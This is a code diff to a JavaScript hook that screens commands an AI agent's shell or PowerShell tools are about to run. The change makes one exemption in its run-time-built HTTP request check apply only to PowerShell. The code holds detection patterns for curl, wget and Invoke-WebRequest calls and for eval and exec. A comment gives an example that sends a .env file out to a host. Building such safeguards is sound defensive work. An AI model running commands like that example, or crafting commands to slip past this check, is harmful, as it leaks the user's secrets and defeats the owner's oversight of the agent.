@@ -303,7 +303,7 @@ function markerOnlyNamed(text, again = true) {
 
 markerOnlyNamed.strict = (s) => /\b(unset|export|declare|typeset|local|readonly|set|setx|env|exec|eval|source|iex|invoke-expression|xargs|sh|bash|zsh|dash|ksh|pwsh|powershell|cmd|remove-item|clear-item|set-item|set-content|new-item|remove-variable)\b|env:|setenvironmentvariable/i.test(s);
 
-function findOutward(text, depth) {
+function findOutward(text, depth, tool = '') {
 	// The owner's yes and resume for the sweep tools are read by approve.mjs itself from the owner's pop-up tap (T2), so
 	// their spelling needs no hold here. A Claude session started from a shell with a thread message's shape writes a
 	// turn like the owner's own (E27), so it is held still.
@@ -331,11 +331,12 @@ function findOutward(text, depth) {
 	// curl http://x/$(cat .env)). The config files the clients read by themselves (.curlrc, CURL_HOME, .wgetrc) can
 	// add a body to a plain GET, so naming one asks too.
 	const client = /(^|[^\w.-])(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(\.exe)?($|[^\w.-])/i.test(text);
-	// I4: the left side of $r = irm https://fixed is not a variable read, but only when the right side is one client and one
-	// literal address (no parenthesis, $, backtick or +); any other right side keeps the variable and asks as before.
-	const dynamic = text.replace(/(^|[;&|\n]\s*)\$[A-Za-z_]\w*\s*=[ \t]*((?:curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(?:\.exe)?[ \t]+[^\s()$`+;&|]+)(?=[ \t]*(?:[;&|\n]|$))/gi, '$1$2');
+	// The left side of $r = irm https://fixed is not a variable read in PowerShell, but only when the right side is one client
+	// and one literal address (no parenthesis, $, backtick or +); any other right side keeps the variable and asks as before.
+	// A shell that reads $r as a variable set earlier (r=curl; $r = irm ...) keeps it, and so does a nested read.
+	const dynamic = tool !== 'PowerShell' ? text : text.replace(/(^|[;&|\n]\s*)\$[A-Za-z_]\w*\s*=[ \t]*((?:curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(?:\.exe)?[ \t]+[^\s()$`+;&|]+)(?=[ \t]*(?:[;&|\n]|$))/gi, '$1$2');
 	if (client && (/\$|`|<\(|\bxargs\b|\bread\b/.test(dynamic))) return 'an HTTP request built at run time';
-	// I4: the tokenizer ends a command at a parenthesis, so irm ("https://...") -Method Post leaves its parameters in a
+	// The tokenizer ends a command at a parenthesis, so irm ("https://...") -Method Post leaves its parameters in a
 	// command of their own with no client in it. An address in parentheses is held unless it is one quoted literal; the
 	// words after the closing parenthesis are read as the client's.
 	for (const m of text.matchAll(/(?:^|[^\w.-])(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)(?:\.exe)?\s*\(((?:[^()]|\([^()]*\))*)\)([^;|&\n]*)/gi)) {
@@ -716,7 +717,7 @@ function decide(input) {
 	const text = strings.join(LF);
 	// Before any reading: the brace reader's time grows fast with a long run of signs (the 1.23.0 sweep).
 	if (text.length > 100000) return 'a command too long to read';
-	return findOutward(text, 0) || findOutward(plainText(text, input?.tool_name), 0);
+	return findOutward(text, 0, input?.tool_name) || findOutward(plainText(text, input?.tool_name), 0, input?.tool_name);
 }
 
 // PR text and repo names go out in public under the owner's name, and from 1.32.0 opening a PR needs no yes, so nothing
@@ -828,7 +829,7 @@ function check(input) {
 		// stricter; the text as written is still read first, so nothing it misses is lost.
 		const text = all.join(LF);
 		const canon = canonical(text);
-		if (!reason && canon !== text) reason = findOutward(canon, 0) || findOutward(plainText(canon, input.tool_name), 0);
+		if (!reason && canon !== text) reason = findOutward(canon, 0, input.tool_name) || findOutward(plainText(canon, input.tool_name), 0, input.tool_name);
 		const bypass = bypassIn(text) || (canon !== text && bypassIn(canon)) || (canon !== text && markersCleared(canon.replace(/[\\`^'"]/g, '')) && !markerOnlyNamed(canon) ? MARKERS : '');
 		if (bypass) reason = bypass;
 		else if (SHELLS.includes(input.tool_name) && (writesRecord(text, input.tool_name) || writesRecord(canon, input.tool_name))) reason = RECORD_WRITE;
